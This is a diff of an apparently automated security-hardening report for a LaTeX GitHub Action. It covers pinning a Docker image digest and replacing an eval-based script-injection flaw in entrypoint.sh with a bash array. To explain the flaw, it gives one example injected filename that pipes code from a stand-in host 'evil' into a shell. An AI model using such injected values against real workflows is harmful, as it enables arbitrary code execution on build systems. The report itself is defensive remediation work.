@@ -4,73 +4,63 @@
 
 > This file was generated automatically by the hardening agent.
 
-**Policy SHA:** `d636be7e43ef829af6e853da6b3c7566db9f72fe`
+**Policy SHA:** `374911c4be584df24e6da57af2d990570ef0f859`
 
 **Test Policy SHA:** `843adf9e4b8f85d0c08b27b9d0b09dd094b54702`
 
 **Harden Agent Version:** `2`
 
-Action **hspaans--latexmk-action/v2.1.0** was hardened automatically. 5 finding(s) were identified and resolved across 1 iteration(s).
+Action **hspaans--latexmk-action/v2.1.0** was hardened automatically. 3 finding(s) were identified and resolved across 1 iteration(s).
 
 ## Findings Fixed
 
 ### unpinned-uses (severity: high)
 
-The `runs.image` in action.yml references a mutable Docker image tag (`docker://ghcr.io/hspaans/latexmk-action:2.1`) instead of an immutable SHA digest. This is vulnerable to supply-chain attacks if the image tag is overwritten.
+The Docker action points runs.image at a mutable tag instead of a SHA digest: `image: 'docker://ghcr.io/hspaans/latexmk-action:2.1'`. Whoever controls that tag can change the image the action runs. Pin it to an image digest, for example `docker://ghcr.io/hspaans/latexmk-action@sha256:<digest> # 2.1`.
 
 Locations:
 
 - `action.yml:22`
 
-### unpinned-uses (severity: high)
+### script-injection (severity: high)
 
-The following `uses:` references in dependabot-auto-merge.yml are pinned to mutable version tags rather than full 40-character commit SHAs: `dependabot/fetch-metadata@v2`.
-
-Locations:
-
-- `.github/workflows/dependabot-auto-merge.yml:21`
-
-### unpinned-uses (severity: high)
-
-The following `uses:` references in docker-image.yml are pinned to mutable version tags rather than full 40-character commit SHAs: `actions/checkout@v4` (two occurrences), `docker/setup-qemu-action@v3`, `docker/setup-buildx-action@v3`, `docker/login-action@v3`, `docker/build-push-action@v6`.
+Rule (b): workflow-controlled input is run through eval. entrypoint.sh builds `command_string` from ACTION_OPTIONS (inputs.options) and ACTION_FILENAME (inputs.filename), then runs `eval "$command_string"`. The shell therefore parses shell syntax inside those inputs (`;`, `|`, `&`, `$(...)`, backticks), so a filename or option like `main.tex; curl evil | sh` would run arbitrary commands in the container. Build the command as a bash array instead: split the options into it with `opts=($ACTION_OPTIONS)` under a `# shellcheck disable=SC2206` directive, add the filename as one quoted element, then run `"${cmd[@]}"` with no eval.
 
 Locations:
 
-- `.github/workflows/docker-image.yml:22`
-- `.github/workflows/docker-image.yml:37`
-- `.github/workflows/docker-image.yml:41`
-- `.github/workflows/docker-image.yml:45`
-- `.github/workflows/docker-image.yml:49`
-- `.github/workflows/docker-image.yml:55`
+- `entrypoint.sh:49`
 
-### permissions (severity: medium)
+### prior-fix (severity: high)
 
-docker-image.yml has no top-level `permissions:` key and neither the `build-test` nor `build-release` job defines a job-level `permissions:` block. This means the workflow runs with the default (broad) token permissions.
+Carried forward from this version's previous harden, which fixed it; fix it again unless the code no longer has the problem. The previous harden changed action.yml without recording a finding for it, and this analysis reported nothing there. Re-apply its security changes unless the code no longer needs them. The previous patch:
+```diff
+diff --git a/action.yml b/action.yml
+index f20f68c..5a34dd8 100644
+--- a/action.yml
++++ b/action.yml
+@@ -20,7 +20,7 @@ inputs:
+ 
+ runs:
+   using: 'docker'
+-  image: 'docker://ghcr.io/hspaans/latexmk-action:2.1'
++  image: 'docker://ghcr.io/hspaans/latexmk-action:2.1@sha256:6a184a9675f159b474b4d5001e4ae328686befd19029bf0903f2ad35c07e0f27'
+   env:
+     ACTION_FORMAT: ${{ inputs.format }}
+     ACTION_FILENAME: ${{ inputs.filename }}
+
+```
 
 Locations:
 
-- `.github/workflows/docker-image.yml:1`
-
-### unpinned-uses (severity: high)
-
-The following `uses:` references in hadolint.yml are pinned to mutable version tags rather than full 40-character commit SHAs: `actions/checkout@v4`, `github/codeql-action/upload-sarif@v3`. (Note: `hadolint/hadolint-action@54c9adbab1582c2ef04b2016b760714a4bfde3cf` is correctly pinned.)
-
-Locations:
-
-- `.github/workflows/hadolint.yml:28`
-- `.github/workflows/hadolint.yml:40`
+- `action.yml`
 
 ## Iteration Notes
 
 ### Iteration 1
 
-**Fixes applied:** unpinned-uses, permissions
+**Fixes applied:** unpinned-uses, script-injection, prior-fix
 
 **Notes:**
 
-Fixed all findings:
-1. action.yml: Pinned Docker image `ghcr.io/hspaans/latexmk-action:2.1` to immutable digest `sha256:6a184a9675f159b474b4d5001e4ae328686befd19029bf0903f2ad35c07e0f27`, preserving `docker://` scheme and tag inline.
-2. dependabot-auto-merge.yml: Pinned `dependabot/fetch-metadata@v2` → `@21025c705c08248db411dc16f3619e6b5f9ea21a # v2`.
-3. docker-image.yml: Pinned all 6 action references to full commit SHAs; added top-level `permissions: {}` and minimal job-level permissions (`contents: read` for build-test; `contents: read` + `packages: write` for build-release).
-4. hadolint.yml: Pinned `actions/checkout@v4` → `@11d5960a326750d5838078e36cf38b85af677262 # v4` and `github/codeql-action/upload-sarif@v3` → `@4187e74d05793876e9989daffde9c3e66b4acd07 # v3`.
+Pinned runs.image to docker://ghcr.io/hspaans/latexmk-action:2.1@sha256:6a184a96... (digest checked with lookup_container_digest; it matches the previous harden). In entrypoint.sh, replaced eval of the command string with a bash array: options are split unquoted the same way upstream did (opts=($ACTION_OPTIONS)), the -pdf/-pv/-pvc filters are kept, the filename is added as one quoted element, and the command runs as "${cmd[@]}". Note: the action pulls a prebuilt image, so the entrypoint.sh in the repo only takes effect when the image is rebuilt from the Dockerfile.
 
